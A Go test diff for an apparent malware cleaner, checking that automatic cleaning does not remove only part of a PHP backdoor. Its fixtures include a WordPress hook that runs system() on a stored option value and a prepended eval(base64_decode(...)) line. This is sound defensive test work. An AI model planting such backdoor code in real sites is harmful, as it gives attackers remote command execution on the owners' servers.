@@ -322,6 +322,37 @@ func TestSurgicalCleanRefusesUnclearFirstBlock(t *testing.T) {
 	}
 }
 
+// A cleaned first block does not vouch for the blocks after it, also when
+// another injected block stood before it.
+func TestAutoCleanRefusesBackdoorAfterSuspectFirstBlock(t *testing.T) {
+	const (
+		first = "<?php $p='system'; $t='q7Z#kP@w9LmX';\n" + remoteLoaderLine + "\n?>\n<?php "
+		hook  = "function h() { global $p; $p(get_option('q')); } add_action('init', 'h');"
+		last  = " ?>\n<?php echo 'site';\n"
+	)
+	prepended := "<?php eval(base64_decode('" + strings.Repeat("QUJDREVGRw==", 20) + "')); ?>\n"
+	for name, content := range map[string]string{
+		"one infection":     first + hook + last,
+		"second infection":  first + hook + last + remoteLoaderLine + "\n",
+		"prepended as well": prepended + first + hook + last,
+	} {
+		t.Run(name, func(t *testing.T) {
+			if got := autoCleanSample(t, content); got != content {
+				t.Fatalf("file changed although the backdoor stays:\n%s", got)
+			}
+		})
+	}
+	site := first + "function h() { return get_option('blogname'); } add_action('init', 'h');" + last
+	want := strings.Replace(site, remoteLoaderLine+"\n", "", 1)
+	for name, content := range map[string]string{"ordinary function": site, "ordinary function, prepended": prepended + site} {
+		t.Run(name, func(t *testing.T) {
+			if got := autoCleanSample(t, content); got != want {
+				t.Fatalf("want only the injection gone, file is now:\n%s", got)
+			}
+		})
+	}
+}
+
 // Once the injected line is gone nothing in the block looks like malware, so
 // the site's own request handling in later blocks is its own business.
 func TestSurgicalCleanKeepsPlainSettingsBlock(t *testing.T) {
